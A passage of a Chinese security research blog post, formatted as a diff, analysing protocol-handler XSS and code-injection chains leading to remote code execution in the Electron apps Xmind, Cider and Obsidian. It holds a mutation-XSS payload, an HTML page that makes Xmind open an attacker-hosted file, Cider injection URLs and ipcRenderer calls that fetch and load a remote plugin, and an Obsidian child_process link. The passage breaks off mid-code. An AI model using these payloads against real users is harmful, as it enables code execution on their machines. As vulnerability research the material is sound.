+<p>而那個 S3 的 url 直接瀏覽時會下載一個 xmind 格式的檔案，然後如果把這個地方的 url 改成是自己的一個 server 也能收到 request，這代表這個功能就如預期是個從 url 下載並開啟檔案的功能。</p>
+
+<p>當然，假設今天 main process 沒有 log，有辦法簡單的找到瀏覽器開啟的 url 是什麼嗎? 這邊的一個做法是直接去逆向網頁上的 JS 看究竟是什麼地方觸發的，然後把 url 抓出來。另一個方法是透過一個很厲害的工具 – <a href="https://learn.microsoft.com/en-us/sysinternals/downloads/procmon">Process Monitor</a> 來做到。這個工具類似 Linux 下的 <code class="language-plaintext highlighter-rouge">strace</code> 可以觀測到 process 所做的各種操作。</p>
+
+<p>下載完開啟後在 filter 中增加一個 <strong>Operation is Process Start</strong> 的條件讓它不要顯示太多無關緊要的資訊，然後再回到 Xmind 的網頁上點 <strong>Open With App</strong> 就能在裡面看到一個 Process Start 的 event，檢視詳細資訊就能在裡面找到它的啟動參數 (url) 了。</p>
+
+<p><img src="/assets/img/blog/20261216/b0465b8a2fbebf165b96a6ace2372bcc.png" alt="" /></p>
+
+<p>總之，目前有個可以<strong>從任何 url 開啟 xmind 檔案</strong>的 protocol handler 可以利用，所以下一步自然是找找看有沒有方法透過這個檔案格式在 Xmind 中拿到 XSS 之類的，因為這次一樣有啟用 <code class="language-plaintext highlighter-rouge">nodeIntegration</code>，所以 XSS = RCE。</p>
+
+<p>經過一些測試發現 Xmind 裡面有個功能是在節點的上面增加<strong>備記</strong>的功能，上面還支援一些 html 的 rich text 的功能:</p>
+
+<p><img src="/assets/img/blog/20261216/244b0ed6d4840c9b19db3f81dbbfd47f.png" alt="" /></p>
+
+<p>這邊透過 renderer 的 DevTools 可知它使用的是 <a href="https://github.com/basecamp/trix">Trix Editor</a>，一個 rich text editor。裡面看起來是有經過 parse 成 DOM tree 之後再 serialize 回 html 的過程，中途還會過濾許多有機會觸發 XSS 的 tag。不過這種操作就讓我想起了之前的 <a href="https://research.securitum.com/mutation-xss-via-mathml-mutation-dompurify-2-0-17-bypass/">Mutation XSS via namespace confusion – DOMPurify &lt; 2.0.17 bypass</a>，它特別說明了在 parse 後又 serialize 回來有可能會造成某些預期外的結果，所以我就拿文章中給的 payload 直接去試，結果真能成功在 Trix Editor 中 XSS。</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;form&gt;&lt;math&gt;&lt;mtext&gt;&lt;/form&gt;&lt;form&gt;&lt;mglyph&gt;&lt;style&gt;</span><span class="o">&lt;/</span><span class="nt">math</span><span class="o">&gt;&lt;</span><span class="nt">img</span> <span class="nt">src</span> <span class="nt">onerror</span><span class="o">=</span><span class="s2">'alert(`XSS`)'</span><span class="o">&gt;</span>
+</code></pre></div></div>
+
+<p>所以剩下就是想辦法構造出一個包含 XSS payload 的 xmind 檔案了，觀察一下可以發現 xmind 格式其實就是一個包含了些圖片和 json 的 zip，而心智圖主要的內容都在 <code class="language-plaintext highlighter-rouge">content.json</code> 之中，只要把<strong>備記</strong>的對應欄位的內容改成 payload 再重新壓回 zip 就能成了。</p>
+
+<p>之後在 Xmind 中打開那個檔案，點擊中間節點右邊的按鈕(展開備記)就能彈出 calc 了:</p>
+
+<p><img src="/assets/img/blog/20261216/fb357cb4c64dfacbf79d57811c47c472.gif" alt="" /></p>
+
+<p>所以最後只要自己找個 server host 一個 html 和能 RCE 的 xmind 檔案弄類似下方的 HTML 就能做到從 protocol handler 達成 RCE 的目標了:</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;button</span> <span class="na">id=</span><span class="s">"trigger"</span><span class="nt">&gt;</span>Trigger<span class="nt">&lt;/button&gt;</span>
+<span class="nt">&lt;script&gt;</span>
+    <span class="nx">trigger</span><span class="p">.</span><span class="nx">onclick</span> <span class="o">=</span> <span class="p">()</span> <span class="o">=&gt;</span> <span class="p">{</span>
+        <span class="kd">const</span> <span class="nx">url</span> <span class="o">=</span> <span class="s2">`</span><span class="p">${</span><span class="nx">location</span><span class="p">.</span><span class="nx">protocol</span><span class="p">}</span><span class="s2">//</span><span class="p">${</span><span class="nx">location</span><span class="p">.</span><span class="nx">host</span><span class="p">}</span><span class="s2">/exp.xmind`</span>
+        <span class="nx">location</span> <span class="o">=</span> <span class="dl">'</span><span class="s1">xmind-zen://editor/open-url?url=</span><span class="dl">'</span> <span class="o">+</span> <span class="nb">encodeURIComponent</span><span class="p">(</span><span class="nx">url</span><span class="p">)</span>
+    <span class="p">}</span>
+<span class="nt">&lt;/script&gt;</span>
+</code></pre></div></div>
+
+<p>另外我在發現這個的過程中知道 Xmind 有個功能是可以在 Xmind 官網分享心智圖的功能 (也就是前面說到的 Gallery)，這個可以在選單的 <strong>檔案 &gt; 分享</strong> 中找到。對於分享出去的心智圖是能直接在網頁上就能顯示的，不用另外安裝 client 也能看到。</p>
+
+<p>所以很自然的想法就是這個 XSS 上傳之後還能不能 XSS? 而結果自然是可以，而且它還不用像前面使用複雜的 mutation XSS，直接用最簡單的 <code class="language-plaintext highlighter-rouge">&lt;img src=x: onerror=alert(document.domain)&gt;</code> 就能彈 alert 了。</p>
+
+<h4 id="cider">Cider</h4>
+
+<p><a href="https://github.com/ciderapp/Cider">Cider</a> 是個跨平台的第三方桌面版 Apple Music，一樣是基於 Electron 開發的。</p>
+
+<p>一開始一樣是先從讀 code 開始，追一下可以找到這個 <a href="https://github.com/ciderapp/Cider/blob/723a9e4df3d35177e695277c5026ec8815d67464/src/main/base/app.ts#L165">LinkHandler</a>。其中的第一個 if 長這樣:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">if</span> <span class="p">(</span><span class="nx">arg</span><span class="p">.</span><span class="nx">includes</span><span class="p">(</span><span class="dl">"</span><span class="s2">auth</span><span class="dl">"</span><span class="p">))</span> <span class="p">{</span>
+  <span class="kd">const</span> <span class="nx">authURI</span> <span class="o">=</span> <span class="nx">arg</span><span class="p">.</span><span class="nx">split</span><span class="p">(</span><span class="dl">"</span><span class="s2">/auth/</span><span class="dl">"</span><span class="p">)[</span><span class="mi">1</span><span class="p">];</span>
+  <span class="k">if</span> <span class="p">(</span><span class="nx">authURI</span><span class="p">.</span><span class="nx">startsWith</span><span class="p">(</span><span class="dl">"</span><span class="s2">lastfm</span><span class="dl">"</span><span class="p">))</span> <span class="p">{</span>
+    <span class="c1">// If we wanted more auth options</span>
+    <span class="nx">console</span><span class="p">.</span><span class="nx">log</span><span class="p">(</span><span class="dl">"</span><span class="s2">token: </span><span class="dl">"</span><span class="p">,</span> <span class="nx">authURI</span><span class="p">.</span><span class="nx">split</span><span class="p">(</span><span class="dl">"</span><span class="s2">lastfm?token=</span><span class="dl">"</span><span class="p">)[</span><span class="mi">1</span><span class="p">]);</span>
+    <span class="nx">utils</span>
+      <span class="p">.</span><span class="nx">getWindow</span><span class="p">()</span>
+      <span class="p">.</span><span class="nx">webContents</span><span class="p">.</span><span class="nx">executeJavaScript</span><span class="p">(</span><span class="s2">`ipcRenderer.send('lastfm:auth', "</span><span class="p">${</span><span class="nx">authURI</span><span class="p">.</span><span class="nx">split</span><span class="p">(</span><span class="dl">"</span><span class="s2">lastfm?token=</span><span class="dl">"</span><span class="p">)[</span><span class="mi">1</span><span class="p">]}</span><span class="s2">")`</span><span class="p">)</span>
+      <span class="p">.</span><span class="k">catch</span><span class="p">(</span><span class="nx">console</span><span class="p">.</span><span class="nx">error</span><span class="p">);</span>
+  <span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<p>這邊 <code class="language-plaintext highlighter-rouge">arg</code> 是 protocol handler 所處理的 url，而經過一些處理之後會和 string concat 後傳入 <code class="language-plaintext highlighter-rouge">executeJavaScript</code>，所以這邊有個很明顯的 code injection。所以理論上 <code class="language-plaintext highlighter-rouge">cider://auth/lastfm?token=""+alert(123)+""</code> 應該要能彈出一個 alert 才對。在 win+R 中輸入也真的能成，但從瀏覽器中觸發時就會失敗。</p>
+
+<p>遇到這種問題時可以直接用前面的方法透過 DevTools 下斷點，或是用 ProcMon 直接去看它到底傳了什麼進去。很快就會發現原來是 <code class="language-plaintext highlighter-rouge">"</code> 這個字元屬於 url 中需要 encode 的字元之一，所以至少這邊沒辦法從瀏覽器觸發。然而如果再稍微多往下看一下會發現這行 <a href="https://github.com/ciderapp/Cider/blob/723a9e4df3d35177e695277c5026ec8815d67464/src/main/base/app.ts#L223">js</a>:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nx">utils</span><span class="p">.</span><span class="nx">getWindow</span><span class="p">().</span><span class="nx">webContents</span><span class="p">.</span><span class="nx">executeJavaScript</span><span class="p">(</span><span class="s2">`app.appRoute('</span><span class="p">${</span><span class="nx">arg</span><span class="p">.</span><span class="nx">split</span><span class="p">(</span><span class="dl">"</span><span class="s2">//</span><span class="dl">"</span><span class="p">)[</span><span class="mi">1</span><span class="p">]}</span><span class="s2">')`</span><span class="p">);</span>
+</code></pre></div></div>
+
+<p>顯然又是個 code injection，不過這次的 string 是用 <code class="language-plaintext highlighter-rouge">'</code> 包圍的，所以 <code class="language-plaintext highlighter-rouge">cider://'+alert(1)+'</code> 才能觸發 alert，而同時 <code class="language-plaintext highlighter-rouge">'</code> 在 url 中是不需要 encode 的，所以這個就能從瀏覽器觸發了。不過主要和它實作的原理有關，在觸發 protocol handler 時需要 Cider 已經是在開啟的狀況下才能觸發。</p>
+
+<p>這次雖然很容易就執行 js 了，但用 DevTools 看會發現它沒有 <code class="language-plaintext highlighter-rouge">require</code> 可以使用，所以可以去看看它的 <code class="language-plaintext highlighter-rouge">webPreferences</code> 部分是<a href="https://github.com/ciderapp/Cider/blob/723a9e4df3d35177e695277c5026ec8815d67464/src/main/base/browserwindow.ts#L335-L346">怎麼做的</a>:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nx">webPreferences</span><span class="p">:</span> <span class="p">{</span>
+  <span class="nl">experimentalFeatures</span><span class="p">:</span> <span class="kc">true</span><span class="p">,</span>
+  <span class="nx">nodeIntegration</span><span class="p">:</span> <span class="kc">true</span><span class="p">,</span>
+  <span class="nx">sandbox</span><span class="p">:</span> <span class="kc">true</span><span class="p">,</span>
+  <span class="nx">allowRunningInsecureContent</span><span class="p">:</span> <span class="kc">true</span><span class="p">,</span>
+  <span class="nx">contextIsolation</span><span class="p">:</span> <span class="kc">false</span><span class="p">,</span>
+  <span class="nx">webviewTag</span><span class="p">:</span> <span class="kc">true</span><span class="p">,</span>
+  <span class="nx">plugins</span><span class="p">:</span> <span class="kc">true</span><span class="p">,</span>
+  <span class="nx">nodeIntegrationInWorker</span><span class="p">:</span> <span class="kc">true</span><span class="p">,</span>
+  <span class="nx">webSecurity</span><span class="p">:</span> <span class="kc">false</span><span class="p">,</span>
+  <span class="nx">preload</span><span class="p">:</span> <span class="nx">join</span><span class="p">(</span><span class="nx">utils</span><span class="p">.</span><span class="nx">getPath</span><span class="p">(</span><span class="dl">"</span><span class="s2">srcPath</span><span class="dl">"</span><span class="p">),</span> <span class="dl">"</span><span class="s2">./preload/cider-preload.js</span><span class="dl">"</span><span class="p">),</span>
+<span class="p">},</span>
+</code></pre></div></div>
+
+<p>它雖然有開啟 <code class="language-plaintext highlighter-rouge">nodeIntegration</code>，但在 <code class="language-plaintext highlighter-rouge">sandbox: true</code> 啟用的狀況下 <code class="language-plaintext highlighter-rouge">nodeIntegration</code> 自然是沒用的。而 <code class="language-plaintext highlighter-rouge">contextIsolation</code> 有沒有開只代表 preload script 和 page 部分有沒有分開而已。</p>
+
+<p>在這種情況下原則上只能透過它 preload/ipc 功能看看有沒有什麼功能能利用，或是透過打 v8 renderer exploit 才有機會繞過 sandbox。這邊當然是先從簡單的 preload/ipc 開始找找看有沒有能利用的功能，例如它 <a href="https://github.com/ciderapp/Cider/blob/723a9e4df3d35177e695277c5026ec8815d67464/src/preload/cider-preload.js#L1">preload script</a> 就直接把 <code class="language-plaintext highlighter-rouge">ipcRenderer</code> 給你了，檢查 <code class="language-plaintext highlighter-rouge">window.ipcRenderer</code> 也確實存在。</p>
+
+<p>所以目前的目標是找找看 main process 處理 ipc message 的地方有沒有什麼功能有機會利用，這部分可以透過直接在 codebase 中搜尋 <code class="language-plaintext highlighter-rouge">ipcMain</code>，找到 <code class="language-plaintext highlighter-rouge">ipcMain.on</code> 或是 <code class="language-plaintext highlighter-rouge">ipcMain.handle</code> 的地方就是了。</p>
+
+<p>找一找會發現它有個從名稱上看起來就很有危險性的 <a href="https://github.com/ciderapp/Cider/blob/723a9e4df3d35177e695277c5026ec8815d67464/src/main/base/browserwindow.ts#L874-L909"><code class="language-plaintext highlighter-rouge">get-github-plugin</code></a>。它做的是簡單來說就是接受一個 GitHub Repo 的 URL (其實用自己的 server 也行)，然後下載檔案後存到 Cider 的 plugins 資料夾中。而它的 <a href="https://github.com/ciderapp/Cider/blob/723a9e4df3d35177e695277c5026ec8815d67464/src/main/base/plugins.ts">plugin</a> 機制基本上就是直接當成 node module require 進來，所以只要能安裝 plugin 就是 RCE 了。</p>
+
+<p>這邊具體來說是建一個 repo 包含 <code class="language-plaintext highlighter-rouge">package.json</code>，裡面是 <code class="language-plaintext highlighter-rouge">{"main": "index.js"}</code>，然後 <code class="language-plaintext highlighter-rouge">index.js</code> 裡面放想執行的 node.js code 即可。接下來就是透過 protocol handler 觸發 code injection，執行以下程式碼即可:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nx">ipcRenderer</span><span class="p">.</span><span class="nx">invoke</span><span class="p">(</span><span class="dl">'</span><span class="s1">get-github-plugin</span><span class="dl">'</span><span class="p">,</span><span class="dl">'</span><span class="s1">https://github.com/USER/REPO</span><span class="dl">'</span><span class="p">)</span>
+<span class="c1">// will be downloaded to %AppData%\Cider\Plugins\gh_.....</span>
+<span class="c1">// wait for a while</span>
+<span class="nx">ipcRenderer</span><span class="p">.</span><span class="nx">invoke</span><span class="p">(</span><span class="dl">'</span><span class="s1">relaunchApp</span><span class="dl">'</span><span class="p">)</span>
+</code></pre></div></div>
+
+<p>這邊之所以要用 <code class="language-plaintext highlighter-rouge">relaunchApp</code> 是因為 plugin 要重新啟動後才會載入，所以配合起來就能馬上執行 plugin 了。</p>
+
+<h4 id="obsidian">Obsidian</h4>
+
+<p><a href="https://obsidian.md/">Obsidian</a> 是個基於 Electron 的閉源筆記軟體，而官方的文件 <a href="https://help.obsidian.md/Advanced+topics/Using+Obsidian+URI">Using Obsidian URI</a> 也說明了一些基本的使用方法:</p>
+
+<ul>
+  <li><code class="language-plaintext highlighter-rouge">obsidian://new?content=123</code> 新增一個 note 以 <code class="language-plaintext highlighter-rouge">123</code> 做為內容</li>
+  <li><code class="language-plaintext highlighter-rouge">obsidian://hook-get-address?x-success=SUCCESS_URI&amp;x-error=FAILED_URI</code></li>
+  <li>…</li>
+</ul>
+
+<p>要分析 Obsidian 的方法也和前面很類似，透過 DevTools 動態 debug 或是直接 unpack source code 出來看都行。Obsidian 要除錯 renderer 的部分很簡單，只要按 Ctrl-Shift-I 就能打開了。</p>
+
+<p>靜態分析的部分稍微有點不同，因為 unpack <code class="language-plaintext highlighter-rouge">app.asar</code> 會發現它只有一個檔案，不過內容並沒有任何混淆也沒有 minify，所以直接讀 code 可知它其實是動態另外抓取 <code class="language-plaintext highlighter-rouge">obsidian.asar</code> 到另一個目錄 (Windows 下是 <code class="language-plaintext highlighter-rouge">%LocalAppData%/Obsidian</code>)，然後再讓 Electron 載入 <code class="language-plaintext highlighter-rouge">obsidian.asar/main.js</code> 執行。所以要另外抓那個檔案再 unpack 才能看到它 main process 究竟執行了什麼。(如果要找不同版本的 <code class="language-plaintext highlighter-rouge">obsidian.asar</code> 可以到<a href="https://github.com/obsidianmd/obsidian-releases/releases">這邊</a>下載)</p>
+
+<p>unpack 之後看 <code class="language-plaintext highlighter-rouge">main.js</code> 應該是個 minified 的檔案(1.2.8 之前沒有 minify)，一樣從 <code class="language-plaintext highlighter-rouge">second-instance</code> 或 <code class="language-plaintext highlighter-rouge">open-url</code> 開始找，最後會看到它把資料傳給 renderer 中的 <code class="language-plaintext highlighter-rouge">OBS_ACT</code> 函數。而 renderer 部分所執行的 code 其實也就在 <code class="language-plaintext highlighter-rouge">obsidian.asar/app.js</code> 中而已，不過最好還是用 DevTools 找到<code class="language-plaintext highlighter-rouge">OBS_ACT</code> 的地方下斷點會比較好 debug。</p>
+
+<p>然後讀一下和那相關的 code 很快就能發現相關的 handler 都有用 <code class="language-plaintext highlighter-rouge">registerObsidianProtocolHandler</code> 註冊，所以主要就 <code class="language-plaintext highlighter-rouge">open</code> <code class="language-plaintext highlighter-rouge">search</code> <code class="language-plaintext highlighter-rouge">new</code> 等主要的幾個 action 而已。</p>
+
+<p>其中有個 <code class="language-plaintext highlighter-rouge">hook-get-address</code> 可以讓外部應用程式取得當前開啟檔案的一些相關資訊，其相關程式碼如下:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nx">i</span><span class="p">.</span><span class="nx">registerObsidianProtocolHandler</span><span class="p">(</span><span class="dl">"</span><span class="s2">hook-get-address</span><span class="dl">"</span><span class="p">,</span> <span class="p">(</span><span class="kd">function</span><span class="p">(</span><span class="nx">e</span><span class="p">)</span> <span class="p">{</span>
+    <span class="kd">var</span> <span class="nx">t</span> <span class="o">=</span> <span class="nx">i</span><span class="p">.</span><span class="nx">getActiveFile</span><span class="p">();</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nx">t</span><span class="p">)</span> <span class="p">{</span>
+        <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nx">h</span><span class="p">(</span><span class="nx">e</span><span class="p">,</span> <span class="nx">t</span><span class="p">))</span> <span class="p">{</span>
+            <span class="kd">var</span> <span class="nx">n</span> <span class="o">=</span> <span class="nx">i</span><span class="p">.</span><span class="nx">app</span><span class="p">.</span><span class="nx">getObsidianUrl</span><span class="p">(</span><span class="nx">t</span><span class="p">);</span>
+            <span class="nx">Et</span><span class="p">(</span><span class="dl">"</span><span class="s2">[</span><span class="dl">"</span><span class="p">.</span><span class="nx">concat</span><span class="p">(</span><span class="nx">t</span><span class="p">.</span><span class="nx">basename</span><span class="p">,</span> <span class="dl">"</span><span class="s2">](</span><span class="dl">"</span><span class="p">).</span><span class="nx">concat</span><span class="p">(</span><span class="nx">n</span><span class="p">,</span> <span class="dl">"</span><span class="s2">)</span><span class="dl">"</span><span class="p">))</span>
+        <span class="p">}</span>
+    <span class="p">}</span> <span class="k">else</span>
+        <span class="nx">e</span><span class="p">.</span><span class="nx">hasOwnProperty</span><span class="p">(</span><span class="dl">"</span><span class="s2">x-error</span><span class="dl">"</span><span class="p">)</span> <span class="o">&amp;&amp;</span> <span class="nb">window</span><span class="p">.</span><span class="nx">open</span><span class="p">(</span><span class="nx">YU</span><span class="p">.</span><span class="nx">addQuery</span><span class="p">(</span><span class="nx">e</span><span class="p">[</span><span class="dl">"</span><span class="s2">x-error</span><span class="dl">"</span><span class="p">],</span> <span class="p">{</span>
+            <span class="na">errorCode</span><span class="p">:</span> <span class="dl">"</span><span class="s2">NotFound</span><span class="dl">"</span><span class="p">,</span>
+            <span class="na">errorMessage</span><span class="p">:</span> <span class="dl">"</span><span class="s2">No file is open at the moment</span><span class="dl">"</span>
+        <span class="p">}))</span>
+<span class="p">}</span>
+<span class="p">))</span>
+</code></pre></div></div>
+
+<p>看到這段 code，熟悉 XSS 的人應該會注意到 <code class="language-plaintext highlighter-rouge">window.open</code> 是個常見的 XSS sink 之一，因為 <code class="language-plaintext highlighter-rouge">window.open('javascript:...')</code> 在瀏覽器中是能觸發 XSS 的。</p>
+
+<p>然而如果用 <code class="language-plaintext highlighter-rouge">obsidian://hook-get-address?x-error=javascript:alert(1)</code> 會發現它根本沒有效果。甚至是直接在 Console 輸入 <code class="language-plaintext highlighter-rouge">window.open('javascript:alert(1)')</code> 都沒有效果。這實際上是因為 Electron 是允許開發者透過 <a href="https://www.electronjs.org/docs/latest/api/web-contents#contentssetwindowopenhandlerhandler"><code class="language-plaintext highlighter-rouge">setWindowOpenHandler</code></a> 接管 <code class="language-plaintext highlighter-rouge">window.open</code> 的行為的。</p>
+
+<p>所以在 <code class="language-plaintext highlighter-rouge">obsidian.asar/main.js</code> 中可以搜尋到這部份的 handler，然後它判斷過一些東西之後最後會接到 <code class="language-plaintext highlighter-rouge">shell.openExternal</code> 的部分。不過它在開啟前會先判斷 protocol 安不安全，不安全的話就會彈 popup 詢問是否要開啟。之所以要這麼做的原因是 <code class="language-plaintext highlighter-rouge">shell.openExternal('file://C:/Windows/System32/calc.exe')</code> 是會彈出計算機的，所以允許任意開啟任意 path 其實是不安全的。它之所以會有這個 warning 應該就是因為之前有這個 report 的緣故: <a href="https://forum.obsidian.md/t/possible-remote-code-execution-through-obsidian-uri-scheme/39743/3">Possible remote code execution through obsidian:// URI scheme</a>。</p>
+
+<p>所以在排除掉這個 <code class="language-plaintext highlighter-rouge">hook-get-address</code> 後，所有可能 handler 中看起來最有趣的也只有 <code class="language-plaintext highlighter-rouge">obsidian://new?content=...</code> 而已，因為如果能 XSS 的話也是能利用 nodeIntegration 有開的性質去 RCE。</p>
+
+<p>直接在 <code class="language-plaintext highlighter-rouge">obsidian.asar/app.js</code> 中搜尋一下可發現它有使用 DOMPurify 來做過濾，所以在一般 markdown/html 層面直接 XSS 基本上是不可能的，除非有 0day。然而 Obsidian 其實不是只支援 markdown 而已，它還能透過 MathJax 顯示一些數學公式，而 MathJax 預設有包含一個 <a href="https://docs.mathjax.org/en/latest/input/tex/extensions/html.html">html extension</a> 可以讓你插入一些 href，所以可以透過 <code class="language-plaintext highlighter-rouge">\href{javascript:require('child_process').exec('calc')}{\text{click me}}</code> 弄一個連結，點下去時就會觸發 XSS to RCE。 (已在 <a href="https://obsidian.md/changelog/2023-05-24-desktop-v1.3.4/">v1.3.4</a> 修復)</p>
+
+<p>不過這個實際上還是不夠理想，還是想找找有沒有什麼直接不用 user interaction 直接 XSS 的方法，首先可以看到它所使用的 DOMPurify config 是:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kd">var</span> <span class="nx">aT</span> <span class="o">=</span> <span class="p">{</span>
+    <span class="na">ALLOW_UNKNOWN_PROTOCOLS</span><span class="p">:</span> <span class="o">!</span><span class="mi">0</span><span class="p">,</span>
+    <span class="na">RETURN_DOM_FRAGMENT</span><span class="p">:</span> <span class="o">!</span><span class="mi">0</span><span class="p">,</span>
+    <span class="na">FORBID_TAGS</span><span class="p">:</span> <span class="p">[</span><span class="dl">'</span><span class="s1">style</span><span class="dl">'</span><span class="p">],</span>
+    <span class="na">ADD_TAGS</span><span class="p">:</span> <span class="p">[</span><span class="dl">'</span><span class="s1">iframe</span><span class="dl">'</span><span class="p">],</span>
+    <span class="na">ADD_ATTR</span><span class="p">:</span> <span class="p">[</span><span class="dl">'</span><span class="s1">frameborder</span><span class="dl">'</span><span class="p">,</span> <span class="dl">'</span><span class="s1">allowfullscreen</span><span class="dl">'</span><span class="p">,</span> <span class="dl">'</span><span class="s1">allow</span><span class="dl">'</span><span class="p">,</span> <span class="dl">'</span><span class="s1">data-tooltip-position</span><span class="dl">'</span><span class="p">]</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<p>最主要的地方是它允許了 iframe，而 iframe 能做什麼呢? 這邊主要要先來了解一下 Obsidian 是怎麼在 renderer 顯示介面的。直接在 Devtools 看可知當前 <code class="language-plaintext highlighter-rouge">location.href</code> 是 <code class="language-plaintext highlighter-rouge">app://obsidian.md/index.html</code>，而這個 <code class="language-plaintext highlighter-rouge">app:</code> 一看就很不一樣。</p>
+
+<p>Obsidian 之所以能這樣做是因為 Electron 提供的一些能讓你自己定義 protocol 的 api，例如 <a href="https://www.electronjs.org/docs/latest/api/protocol#protocolregisterfileprotocolscheme-handler-deprecated">registerFileProtocol</a> 就是其中之一。在 <code class="language-plaintext highlighter-rouge">obsidian.asar/main.js</code> 中也能找到這段 code:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kd">function</span> <span class="nx">isUncPath</span><span class="p">(</span><span class="nx">path</span><span class="p">)</span> <span class="p">{</span>
+    <span class="k">return</span> <span class="k">typeof</span> <span class="nx">path</span> <span class="o">===</span> <span class="dl">'</span><span class="s1">string</span><span class="dl">'</span> <span class="o">&amp;&amp;</span> <span class="sr">/^</span><span class="se">[\\\/]{2,}[^\\\/]</span><span class="sr">+</span><span class="se">[\\\/]</span><span class="sr">+</span><span class="se">[^\\\/]</span><span class="sr">+/</span><span class="p">.</span><span class="nx">test</span><span class="p">(</span><span class="nx">path</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="nx">protocol</span><span class="p">.</span><span class="nx">registerFileProtocol</span><span class="p">(</span><span class="dl">'</span><span class="s1">app</span><span class="dl">'</span><span class="p">,</span> <span class="p">(</span><span class="nx">req</span><span class="p">,</span> <span class="nx">callback</span><span class="p">)</span> <span class="o">=&gt;</span> <span class="p">{</span>
+    <span class="kd">let</span> <span class="nx">url</span> <span class="o">=</span> <span class="nx">req</span><span class="p">.</span><span class="nx">url</span><span class="p">;</span>
+    <span class="kd">let</span> <span class="nx">noframe</span> <span class="o">=</span> <span class="kc">false</span><span class="p">;</span>
+    <span class="c1">// Strip query and hash components</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nx">url</span><span class="p">.</span><span class="nx">indexOf</span><span class="p">(</span><span class="dl">'</span><span class="s1">?</span><span class="dl">'</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
+        <span class="nx">url</span> <span class="o">=</span> <span class="nx">url</span><span class="p">.</span><span class="nx">substr</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="nx">url</span><span class="p">.</span><span class="nx">indexOf</span><span class="p">(</span><span class="dl">'</span><span class="s1">?</span><span class="dl">'</span><span class="p">));</span>
+    <span class="p">}</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nx">url</span><span class="p">.</span><span class="nx">indexOf</span><span class="p">(</span><span class="dl">'</span><span class="s1">#</span><span class="dl">'</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
+        <span class="nx">url</span> <span class="o">=</span> <span class="nx">url</span><span class="p">.</span><span class="nx">substr</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="nx">url</span><span class="p">.</span><span class="nx">indexOf</span><span class="p">(</span><span class="dl">'</span><span class="s1">#</span><span class="dl">'</span><span class="p">));</span>
+    <span class="p">}</span>
+    <span class="kd">let</span> <span class="nx">isAppUrl</span> <span class="o">=</span> <span class="nx">url</span><span class="p">.</span><span class="nx">indexOf</span><span class="p">(</span><span class="nx">APP_URL_ROOT</span><span class="p">)</span> <span class="o">===</span> <span class="mi">0</span><span class="p">;</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nx">isAppUrl</span><span class="p">)</span> <span class="p">{</span>
+        <span class="nx">url</span> <span class="o">=</span> <span class="nb">decodeURIComponent</span><span class="p">(</span><span class="nx">url</span><span class="p">.</span><span class="nx">substr</span><span class="p">(</span><span class="nx">APP_URL_ROOT</span><span class="p">.</span><span class="nx">length</span><span class="p">));</span>
+        <span class="nx">url</span> <span class="o">=</span> <span class="nx">path</span><span class="p">.</span><span class="nx">resolve</span><span class="p">(</span><span class="nx">path</span><span class="p">.</span><span class="nx">join</span><span class="p">(</span><span class="nx">RES_PATH</span><span class="p">,</span> <span class="nx">url</span><span class="p">));</span>
+        <span class="c1">// Disallow path traversal on the app resource origin</span>
+        <span class="k">if</span> <span class="p">(</span><span class="nx">url</span><span class="p">.</span><span class="nx">indexOf</span><span class="p">(</span><span class="nx">path</span><span class="p">.</span><span class="nx">resolve</span><span class="p">(</span><span class="nx">RES_PATH</span><span class="p">))</span> <span class="o">!==</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
+            <span class="nx">url</span> <span class="o">=</span> <span class="dl">''</span><span class="p">;</span>
+        <span class="p">}</span>
+        <span class="c1">// Disallow iframing anything in obsidian's app path</span>
+        <span class="nx">noframe</span> <span class="o">=</span> <span class="kc">true</span><span class="p">;</span>
+    <span class="p">}</span>
+    <span class="k">else</span> <span class="k">if</span> <span class="p">(</span><span class="nx">url</span><span class="p">.</span><span class="nx">indexOf</span><span class="p">(</span><span class="nx">FILE_ROOT</span><span class="p">)</span> <span class="o">===</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
+        <span class="nx">url</span> <span class="o">=</span> <span class="nb">decodeURIComponent</span><span class="p">(</span><span class="nx">url</span><span class="p">.</span><span class="nx">substr</span><span class="p">(</span><span class="nx">FILE_ROOT</span><span class="p">.</span><span class="nx">length</span><span class="p">));</span>
+        <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nx">isWin</span><span class="p">)</span> <span class="p">{</span>
+            <span class="nx">url</span> <span class="o">=</span> <span class="dl">'</span><span class="s1">/</span><span class="dl">'</span> <span class="o">+</span> <span class="nx">url</span><span class="p">;</span>
+        <span class="p">}</span>
+        <span class="nx">url</span> <span class="o">=</span> <span class="nx">path</span><span class="p">.</span><span class="nx">resolve</span><span class="p">(</span><span class="nx">url</span><span class="p">);</span>
+        <span class="c1">// Disallow framing if the path is a UNC path</span>
+        <span class="k">if</span> <span class="p">(</span><span class="nx">isUncPath</span><span class="p">(</span><span class="nx">url</span><span class="p">))</span> <span class="p">{</span>
